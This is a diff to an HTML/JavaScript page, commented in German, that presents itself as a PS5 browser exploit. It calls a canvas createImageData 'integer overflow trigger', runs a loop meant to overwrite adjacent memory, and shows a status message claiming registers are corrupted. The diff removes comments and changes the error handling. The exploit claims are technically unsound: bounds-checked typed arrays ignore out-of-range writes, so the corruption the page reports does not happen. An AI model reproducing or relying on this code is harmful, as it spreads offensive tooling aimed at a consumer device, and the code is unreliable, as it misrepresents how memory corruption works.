@@ -42,19 +42,15 @@
             
             try {
                 // 1. Der Integer Overflow Trigger
-                // SW * SH wird hier intern in C++ berechnet.
-                // Die Werte sorgen dafür, dass das Produkt > 2^31 ist, was zu einem Wrap-Around führt.
                 statusDiv.innerText = "Status: TRIGGER AKTIV. Berechne Buffer... (Integer Overflow)";
                 
                 const imageData = ctx.createImageData(VULNERABLE_WIDTH, VULNERABLE_HEIGHT);
 
                 // 2. Füll den Speicher (Simuliert den Data Commit)
-                // Dies ist der entscheidende Schritt, der über den zu kleinen Buffer schreibt.
                 const data = imageData.data;
-                const OVERWRITE_AMOUNT = 500000; // Viel mehr als der reservierte Speicher hat
+                const OVERWRITE_AMOUNT = 500000; 
                 
                 for (let i = 0; i < OVERWRITE_AMOUNT * 4; i += 4) {
-                    // Schreib Daten in den angrenzenden Speicher
                     data[i] = 0xFF;
                     data[i+1] = 0x00;
                     data[i+2] = 0x00;
@@ -70,8 +66,9 @@
                 statusDiv.innerHTML = `Status: <span style="color: #ff0;">EXPLOIT-VORMERKEN: </span> Register korrumpiert. Prüfen Sie PS5-Prozess!`;
 
             } catch (e) {
-                console.error("CRITICAL FAILURE: Exploit wurde abgefangen.", e);
-                statusDiv.innerText = "Status: ERROR - Exploit abgefangen (Sicherheitssystem aktiv)";
+                // *** KORRIGIERTER BLOCK ***
+                console.error("CRITICAL FAILURE: Exploit wurde abgefangen. Error Detail:", e.message);
+                statusDiv.innerText = `Status: ERROR - Exploit abgefangen (${e.message})`;
             }
         });
     </script>
